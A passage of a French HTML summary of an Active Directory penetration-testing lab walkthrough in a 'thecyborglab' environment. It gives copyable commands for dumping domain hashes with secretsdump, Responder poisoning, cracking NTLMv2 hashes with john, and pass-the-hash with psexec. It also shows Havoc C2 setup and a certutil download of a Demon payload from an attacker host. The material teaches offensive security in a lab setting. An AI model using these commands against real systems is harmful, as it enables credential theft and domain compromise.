+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-m<span class="w"> </span><span class="s1">'Domain Admins'</span>
+</code></pre></section><p>Le lab montre <code>user1</code> membre d’un groupe privilégié.</p>
+<hr/>
+<h2 class="anchor-heading" id="34-dump-des-hashes-avec-impacket">34. Dump des hashes avec Impacket</h2>
+<p>Commande écrite dans le PDF :</p>
+<span class="cmd-anchor" id="cmd-1598"></span><div class="cmd-reference">CMD-1598 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">impacket-secretsdump<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/</span><span class="nv">$user</span><span class="s2">:</span><span class="nv">$password</span><span class="s2">@</span><span class="nv">$ip</span><span class="s2">"</span>
+</code></pre></section><blockquote>
+<p><strong>Note :</strong> le script Impacket est généralement nommé <code>secretsdump.py</code>, mais le PDF affiche <code>secretdump.py</code>. Ce résumé conserve la forme de la source.</p>
+</blockquote>
+<p>Résultat recherché :</p>
+<span class="cmd-anchor" id="cmd-1599"></span><div class="cmd-reference">CMD-1599 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">Domain users
+Administrator
+krbtgt
+NTLM hashes
+</code></pre></section><p>Le document explique que ces hashes peuvent ensuite servir pour :</p>
+<span class="cmd-anchor" id="cmd-1600"></span><div class="cmd-reference">CMD-1600 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">Pass-the-Hash
+Golden/Silver ticket scenarios
+Lateral movement
+Domain dominance
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="35-responder">35. Responder</h2>
+<p>Commande :</p>
+<span class="cmd-anchor" id="cmd-1601"></span><div class="cmd-reference">CMD-1601 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">responder<span class="w"> </span>-I<span class="w"> </span><span class="s2">"</span><span class="nv">$iface</span><span class="s2">"</span><span class="w"> </span>--wpad<span class="w"> </span>-v
+</code></pre></section><p>Le PDF décrit Responder comme un outil de poisoning :</p>
+<span class="cmd-anchor" id="cmd-1602"></span><div class="cmd-reference">CMD-1602 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">LLMNR
+NBT-NS
+MDNS
+</code></pre></section><p>avec des serveurs d’authentification rogue :</p>
+<span class="cmd-anchor" id="cmd-1603"></span><div class="cmd-reference">CMD-1603 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">HTTP
+SMB
+MSSQL
+FTP
+LDAP
+</code></pre></section><p>et support d’authentification :</p>
+<span class="cmd-anchor" id="cmd-1604"></span><div class="cmd-reference">CMD-1604 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">NTLMv1
+NTLMv2
+LMv2
+NTLMSSP
+Basic HTTP
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="36-scenario-responder-http">36. Scénario Responder HTTP</h2>
+<p>Le document montre un utilisateur qui accède à un nom invalide :</p>
+<span class="cmd-anchor" id="cmd-1605"></span><div class="cmd-reference">CMD-1605 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">http://thecyborglab/
+</code></pre></section><p>Responder répond alors à la requête et provoque une tentative d’authentification.</p>
+<p>Résultat :</p>
+<span class="cmd-anchor" id="cmd-1606"></span><div class="cmd-reference">CMD-1606 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">NTLMv2 hash de user1
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="37-cracking-ntlmv2">37. Cracking NTLMv2</h2>
+<span class="cmd-anchor" id="cmd-1607"></span><div class="cmd-reference">CMD-1607 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">john<span class="w"> </span><span class="s2">"</span><span class="nv">$ntlmfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--wordlist<span class="o">=</span>./PasswordList.txt
+</code></pre></section><p>Le document montre ensuite un autre exemple via SMB.</p>
+<hr/>
+<h2 class="anchor-heading" id="38-scenario-responder-smb">38. Scénario Responder SMB</h2>
+<p>Depuis une machine Windows :</p>
+<span class="cmd-anchor" id="cmd-1608"></span><div class="cmd-reference">CMD-1608 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">\\thecyborglab
+</code></pre></section><p>Responder capture alors un hash NTLMv2.</p>
+<p>Le screenshot montre un exemple avec le compte :</p>
+<p><em>Bloc technique identique fusionné : <span class="historic-ref" title="Référence historique externe à ce résumé">voir CMD-0938 (référence historique hors fiche)</span>.</em></p>
+<p>Cracking :</p>
+<span class="cmd-anchor" id="cmd-1609"></span><div class="cmd-reference">CMD-1609 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">john<span class="w"> </span>ntlmhash.txt<span class="w"> </span><span class="se">\</span>
+--wordlist<span class="o">=</span>./PasswordList.txt
+</code></pre></section><hr/>
+<div class="phase-mark" data-part="39–42">Mouvement latéral</div><h2 class="anchor-heading" id="39-lateral-movement">39. Lateral Movement</h2>
+<p>Le document explique que le mouvement latéral devient possible une fois des <strong>credentials ou hashes valides</strong> obtenus.</p>
+<p>Il mentionne une mauvaise pratique fréquente :</p>
+<blockquote>
+<p>réutiliser le même mot de passe local Administrator sur plusieurs workstations lorsqu’une solution de type LAPS n’est pas déployée.</p>
+</blockquote>
+<hr/>
+<h2 class="anchor-heading" id="40-pass-the-hash-attack">40. Pass-The-Hash Attack</h2>
+<p>Accès à une workstation :</p>
+<span class="cmd-anchor" id="cmd-1610"></span><div class="cmd-reference">CMD-1610 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./psexec.py<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/administrator@</span><span class="nv">$pc1</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-hashes<span class="w"> </span><span class="s2">"</span><span class="nv">$hashes</span><span class="s2">"</span>
+</code></pre></section><p>Concept :</p>
+<span class="cmd-anchor" id="cmd-1611"></span><div class="cmd-reference">CMD-1611 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">NTLM hash
+   ↓
+Authentication
+   ↓
+Remote execution
+   ↓
+No clear-text password required
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="41-pth-contre-le-domain-controller">41. PTH contre le Domain Controller</h2>
+<span class="cmd-anchor" id="cmd-1612"></span><div class="cmd-reference">CMD-1612 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./psexec.py<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/administrator@</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-hashes<span class="w"> </span><span class="s2">"</span><span class="nv">$hashes</span><span class="s2">"</span>
+</code></pre></section><p>Le screenshot montre l’accès distant au DC avec le hash Administrator.</p>
+<hr/>
+<h2 class="anchor-heading" id="42-powershell-remoting">42. PowerShell Remoting</h2>
+<p>Une fois sur le DC via PsExec, le document ouvre PowerShell :</p>
+<span class="cmd-anchor" id="cmd-1613"></span><div class="cmd-reference">CMD-1613 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">powershell
+</code></pre></section><p>Puis utilise :</p>
+<span class="cmd-anchor" id="cmd-1614"></span><div class="cmd-reference">CMD-1614 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">powershell</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code"><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">PC1</span><span class="p">.</span><span class="n">thecyborg</span><span class="p">.</span><span class="n">lab</span>
+</code></pre></section><p>Pour PC2 :</p>
+<span class="cmd-anchor" id="cmd-1615"></span><div class="cmd-reference">CMD-1615 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">powershell</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code"><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">PC2</span><span class="p">.</span><span class="n">thecyborg</span><span class="p">.</span><span class="n">lab</span>
+</code></pre></section><p>Objectif :</p>
+<span class="cmd-anchor" id="cmd-1616"></span><div class="cmd-reference">CMD-1616 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">DC
+ ├── PC1
+ └── PC2
+</code></pre></section><p>Le mouvement latéral se fait ici à partir d’un contexte privilégié.</p>
+<hr/>
+<div class="phase-mark" data-part="43–49">Havoc et C2</div><h2 class="anchor-heading" id="43-havoc-c2-framework">43. Havoc C2 Framework</h2>
+<p>Le document utilise Havoc comme exemple de Command &amp; Control open source.</p>
+<p>Il compare conceptuellement C2 à des frameworks comme :</p>
+<span class="cmd-anchor" id="cmd-1617"></span><div class="cmd-reference">CMD-1617 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">Cobalt Strike
+Brute Ratel
+Havoc
+</code></pre></section><p>mais choisit Havoc pour la démonstration.</p>
+<hr/>
+<h2 class="anchor-heading" id="44-configuration-havoc">44. Configuration Havoc</h2>
+<p>Modifier le profil :</p>
+<span class="cmd-anchor" id="cmd-1618"></span><div class="cmd-reference">CMD-1618 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">nano<span class="w"> </span>/usr/share/havoc/profiles/havoc.yaotl
+</code></pre></section><p>Lancer le serveur :</p>
+<span class="cmd-anchor" id="cmd-1619"></span><div class="cmd-reference">CMD-1619 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">havoc<span class="w"> </span>server<span class="w"> </span>--profile<span class="w"> </span>/user/share/havoc/profiles/havoc.yaotl
+</code></pre></section><blockquote>
+<p>Le PDF affiche <code>/user/share/...</code> dans la commande serveur, alors que le fichier de configuration montré se trouve sous <code>/usr/share/...</code>. Cette incohérence est conservée comme dans la source.</p>
+</blockquote>
+<hr/>
+<h2 class="anchor-heading" id="45-client-havoc">45. Client Havoc</h2>
+<span class="cmd-anchor" id="cmd-1620"></span><div class="cmd-reference">CMD-1620 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">havoc<span class="w"> </span>client
+</code></pre></section><p>Dans l’interface :</p>
+<span class="cmd-anchor" id="cmd-1621"></span><div class="cmd-reference">CMD-1621 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">View
+  ↓
+Listener
+  ↓
+Add
+</code></pre></section><p>Le screenshot montre un listener HTTP configuré depuis le client.</p>
+<hr/>
+<h2 class="anchor-heading" id="46-generation-du-payload-havoc">46. Génération du payload Havoc</h2>
+<p>Dans l’interface :</p>
+<span class="cmd-anchor" id="cmd-1622"></span><div class="cmd-reference">CMD-1622 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">Attack
+  ↓
+Payload
+  ↓
+Generate
+</code></pre></section><p>Le document montre un payload de type <strong>Demon</strong>, architecture x64, format Windows EXE.</p>
+<hr/>
+<h2 class="anchor-heading" id="47-hebergement-du-payload">47. Hébergement du payload</h2>
+<p>Sur Kali :</p>
+<span class="cmd-anchor" id="cmd-1623"></span><div class="cmd-reference">CMD-1623 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python<span class="w"> </span>-m<span class="w"> </span>http.server<span class="w"> </span><span class="m">9090</span>
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="48-delivery-du-payload-depuis-une-session-pth">48. Delivery du payload depuis une session PTH</h2><blockquote><p>Sur la cible Windows, CMD ne sait pas interpréter les variables Bash ; l’adresse du serveur HTTP reste celle de l’exemple d’origine.</p></blockquote>
+<p>Accès PTH :</p>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1612) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./psexec.py<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/administrator@</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-hashes<span class="w"> </span><span class="s2">"</span><span class="nv">$hashes</span><span class="s2">"</span>
+</code></pre></section><p>Download du payload :</p>
+<span class="cmd-anchor" id="cmd-1624"></span><div class="cmd-reference">CMD-1624 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">cmd</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">certutil.exe -urlcache -f \
+http://192.168.192.128:9090/demon.x64.exe \
+demon.exe
+</code></pre></section><p>Exécution :</p>
+<span class="cmd-anchor" id="cmd-1625"></span><div class="cmd-reference">CMD-1625 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">cmd</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">demon.exe
+</code></pre></section><p>Résultat :</p>
+<span class="cmd-anchor" id="cmd-1626"></span><div class="cmd-reference">CMD-1626 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">Native shell / PTH
+   ↓
+Download C2 payload
+   ↓
+Execute
+   ↓
+Havoc session
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="49-replication-vers-pc1-et-pc2">49. Réplication vers PC1 et PC2</h2>
+<p>La page 27 montre visuellement plusieurs sessions Havoc actives simultanément :</p>
+<span class="cmd-anchor" id="cmd-1627"></span><div class="cmd-reference">CMD-1627 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">Domain Controller
+PC1
+PC2
+</code></pre></section><p>Le but est de centraliser le contrôle des machines compromises depuis le C2.</p>
+<hr/>
